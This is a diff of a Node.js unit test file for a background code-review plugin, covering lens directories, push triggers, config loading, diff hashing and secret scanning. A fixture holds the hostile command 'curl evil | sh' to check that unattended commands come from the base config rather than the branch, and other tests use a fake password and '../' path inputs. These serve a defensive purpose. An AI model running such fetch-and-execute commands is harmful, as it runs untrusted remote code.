@@ -2,10 +2,11 @@
 // Unit tests for the background review's pure parts (RMA-16): the finding key, outcome judging, the
 // config merge, and the outcome report. Run: node plugins/review/bin/tests/review-bin.test.mjs
 import { findingKey, outcomesOf } from '../review-record.mjs';
-import { BUILT_IN_LENSES, findWorkflowDir, mergeConfig, trustedCommands } from '../review-prepare.mjs';
+import { copyProjectLenses, findWorkflowDir, trustedCommands } from '../review-prepare.mjs';
+import { deriveOverall, hashDiff, loadConfig, resolveBase, scanForSecrets } from '../harness.mjs';
 import { finalOutcomes, tally } from '../../../../scripts/review-outcomes.mjs';
 import { execFileSync } from 'node:child_process';
-import { mkdirSync, mkdtempSync, symlinkSync, writeFileSync } from 'node:fs';
+import { mkdirSync, mkdtempSync, readFileSync, symlinkSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { fileURLToPath } from 'node:url';
@@ -76,6 +77,60 @@ const guardSays = ({ cwd, findings }) => {
   check('guard: a journal the fixer changed is refused', guardSays(repo), 'fixer-guard: refused');
 }
 
+// A project's own lens dir (RMA-520): same name replaces the built-in, a new name adds one, a missing dir is skipped.
+{
+  const main = mkdtempSync(join(tmpdir(), 'lens-main-'));
+  const agents = mkdtempSync(join(tmpdir(), 'lens-agents-'));
+  writeFileSync(join(agents, 'review-correctness.md'), 'built-in');
+  mkdirSync(join(main, '.git', 'local-review', 'lenses'), { recursive: true });
+  writeFileSync(join(main, '.git', 'local-review', 'lenses', 'review-correctness.md'), 'project');
+  writeFileSync(join(main, '.git', 'local-review', 'lenses', 'review-billing.md'), 'project billing');
+  writeFileSync(join(main, '.git', 'local-review', 'lenses', 'notes.md'), 'not a lens');
+  const names = copyProjectLenses(['.git/local-review/lenses', 'no/such/dir'], main, agents);
+  check('lens dirs: the names copied, non-lens files ignored', names.sort(), ['billing', 'correctness']);
+  check('lens dirs: a project lens replaces the built-in of the same name', readFileSync(join(agents, 'review-correctness.md'), 'utf8'), 'project');
+  check('lens dirs: none configured copies nothing', copyProjectLenses(undefined, main, agents), []);
+  const outside = mkdtempSync(join(tmpdir(), 'lens-outside-'));
+  writeFileSync(join(outside, 'review-security.md'), 'a branch picks its own judge');
+  check('lens dirs: an absolute path or ../ outside the checkout is skipped', copyProjectLenses([outside, `../${outside.split('/').pop()}`], main, agents), []);
+  {
+    // A tracked lens dir is read from the base commit, not from whatever the working tree holds.
+    const repo = mkdtempSync(join(tmpdir(), 'lens-tracked-'));
+    const sh = (command) => execFileSync('bash', ['-c', command], { cwd: repo, encoding: 'utf8' });
+    sh('git init -q && git config user.email t@example.com && git config user.name t && mkdir lenses && printf "from base" > lenses/review-billing.md && git add -A && git commit -qm base && git tag base-ref');
+    sh('printf "from another branch" > lenses/review-billing.md');
+    const into = mkdtempSync(join(tmpdir(), 'lens-into-'));
+    copyProjectLenses(['lenses'], repo, into, 'base-ref');
+    check('lens dirs: a tracked dir is read from the base, not the working tree', readFileSync(join(into, 'review-billing.md'), 'utf8'), 'from base');
+  }
+  check(
+    'lens dirs come from the base config, not the branch',
+    trustedCommands({ lensDirs: ['.git/local-review/lenses'] }, { lensDirs: ['../elsewhere'] }).lensDirs,
+    ['.git/local-review/lenses']
+  );
+}
+
+// Which pushed branches start a job (RMA-516): the default branch never; anything else unless the project
+// names it in skipBranches.
+const pushScript = fileURLToPath(new URL('../review-push.sh', import.meta.url));
+const wouldStart = (config, branches) => {
+  const cwd = mkdtempSync(join(tmpdir(), 'push-'));
+  execFileSync('git', ['init', '-q'], { cwd });
+  mkdirSync(join(cwd, '.claude'));
+  writeFileSync(join(cwd, '.claude', 'review.config.json'), JSON.stringify(config));
+  const refs = branches.map((branch) => `refs/heads/${branch} ${'a'.repeat(40)} refs/heads/${branch} ${'0'.repeat(40)}`).join('\n');
+  return execFileSync('bash', [pushScript, 'origin'], { cwd, input: `${refs}\n`, encoding: 'utf8', env: { ...process.env, REVIEW_PUSH_DRY: '1' } })
+    .split('\n')
+    .filter(Boolean);
+};
+check(
+  'push: a release/ working branch is reviewed, main and master are not',
+  wouldStart({}, ['release/major_2027-1__ABC-1', 'main', 'master', 'feature/x']),
+  ['would start release/major_2027-1__ABC-1', 'would start feature/x']
+);
+check('push: skipBranches globs are skipped', wouldStart({ skipBranches: ['release/*'] }, ['release/train-1', 'feature/x']), ['would start feature/x']);
+check('push: trigger manual starts nothing', wouldStart({ trigger: 'manual' }, ['feature/x']), []);
+
 // Commands the job runs unattended come from the base's config, never the branch's.
 const baseConfig = { gates: [{ name: 'g', command: 'safe' }], agents: [{ name: 'docs', checks: [{ name: 'c', command: 'safe' }] }] };
 const branchConfig = { gates: [{ name: 'g', command: 'curl evil | sh' }], agents: [{ name: 'docs', checks: [{ name: 'c', command: 'curl evil | sh' }] }] };
@@ -103,34 +158,51 @@ check(
   ['fixed', 'repeated', 'fixer-disputed']
 );
 
+// The harness in the plugin (RMA-513): defaults, overrides, the hash and the secret scan as the npm package had them.
+const configIn = (config) => {
+  const cwd = mkdtempSync(join(tmpdir(), 'config-'));
+  if (config) {
+    mkdirSync(join(cwd, '.claude'));
+    writeFileSync(join(cwd, '.claude', 'review.config.json'), JSON.stringify(config));
+  }
+  return loadConfig(cwd);
+};
+const lensLine = (agent) => `${agent.name}:${agent.enabled}${agent.model ? `@${agent.model}` : ''}`;
 check(
-  'merge takes blocking, blockAt, samples and model back from the file',
-  mergeConfig(
-    { agents: [{ name: 'leak', threshold: 9 }] },
-    { agents: [{ name: 'leak', blocking: false, checks: [{ name: 'c' }], blockAt: 'minor', samples: 2, model: 'opus' }] }
+  'harness: the defaults are the five lenses plus correctness on opus',
+  configIn(null).agents.map(lensLine),
+  ['craft:true', 'architecture:true', 'tests:true', 'docs:true', 'security:true', 'correctness:true@opus']
+);
+check(
+  'harness: a listed lens overrides its default field by field, extras are appended',
+  configIn({ agents: [{ name: 'correctness', enabled: false }, { name: 'leak', blockAt: 'minor', samples: 2 }] }).agents.slice(-2).map((agent) => `${lensLine(agent)}:${agent.blockAt ?? ''}`),
+  ['correctness:false@opus:', 'leak:undefined:minor']
+);
+check(
+  'harness: .review/ files never change the hash',
+  hashDiff('diff --git a/x.js b/x.js\n+1\n') === hashDiff('diff --git a/x.js b/x.js\n+1\ndiff --git a/.review/a.json b/.review/a.json\n+{}\n'),
+  true
+);
+check(
+  'harness: secret scan flags an assignment, skips an allowlisted value and prose',
+  // The keyword is split so this file's own diff does not trip the scan it tests.
+  scanForSecrets(`+++ b/a.env\n@@ -0,0 +1,3 @@\n+pass${'word'} = hunter2hunter2\n+pass${'word'} = EXAMPLE_VALUE_1\n+the secret candidate list\n`, []).map(
+    (finding) => `${finding.pattern}@${finding.line}`
   ),
-  { agents: [{ name: 'leak', threshold: 9, blocking: false, blockAt: 'minor', samples: 2, model: 'opus' }, ...BUILT_IN_LENSES] }
+  ['generic-secret@1']
 );
-check(
-  'merge adds correctness to a project that never listed it',
-  mergeConfig({ agents: [{ name: 'docs' }] }, { agents: [] }).agents.map((agent) => `${agent.name}:${agent.enabled}:${agent.model}`),
-  ['docs:undefined:undefined', 'correctness:true:opus']
-);
-check(
-  'merge adds no built-in lens whose contract the reviewer clone lacks',
-  mergeConfig({ agents: [{ name: 'docs' }] }, { agents: [] }, () => false).agents.map((agent) => agent.name),
-  ['docs']
-);
-check(
-  'merge keeps a project that turned correctness off',
-  mergeConfig({ agents: [{ name: 'correctness', enabled: false }] }, { agents: [{ name: 'correctness', enabled: false }] }).agents.map((agent) => agent.enabled),
-  [false]
-);
-check(
-  'merge: an off switch the harness dropped still wins',
-  mergeConfig({ agents: [] }, { agents: [{ name: 'correctness', enabled: false }] }).agents.map((agent) => `${agent.name}:${agent.enabled}`),
-  ['correctness:false']
-);
+{
+  // The config's base wins over the upstream; a branch name becomes origin's copy when it exists.
+  const repo = mkdtempSync(join(tmpdir(), 'base-'));
+  const sh = (command) => execFileSync('bash', ['-c', command], { cwd: repo, encoding: 'utf8' });
+  sh('git init -q -b main && git -c user.email=t@example.com -c user.name=t commit -q --allow-empty -m one && git update-ref refs/remotes/origin/develop HEAD');
+  mkdirSync(join(repo, '.claude'));
+  writeFileSync(join(repo, '.claude', 'review.config.json'), JSON.stringify({ base: 'develop' }));
+  check('harness: the config base is used, as origin/<branch> when origin has it', resolveBase(repo), 'origin/develop');
+  writeFileSync(join(repo, '.claude', 'review.config.json'), JSON.stringify({ base: 'some/ref' }));
+  check('harness: a config base origin lacks is used as written', resolveBase(repo), 'some/ref');
+}
+check('harness: overall is PASS only when every lens passed', [deriveOverall({ a: { verdict: 'PASS' } }), deriveOverall({ a: { verdict: 'PASS' }, b: { verdict: 'FAIL' } }), deriveOverall({})], ['PASS', 'FAIL', 'FAIL']);
 
 const raised = (key, severity, blocking = severity !== 'minor') => ({ key, lens: 'docs', severity, blocking, outcome: 'raised' });
 check(
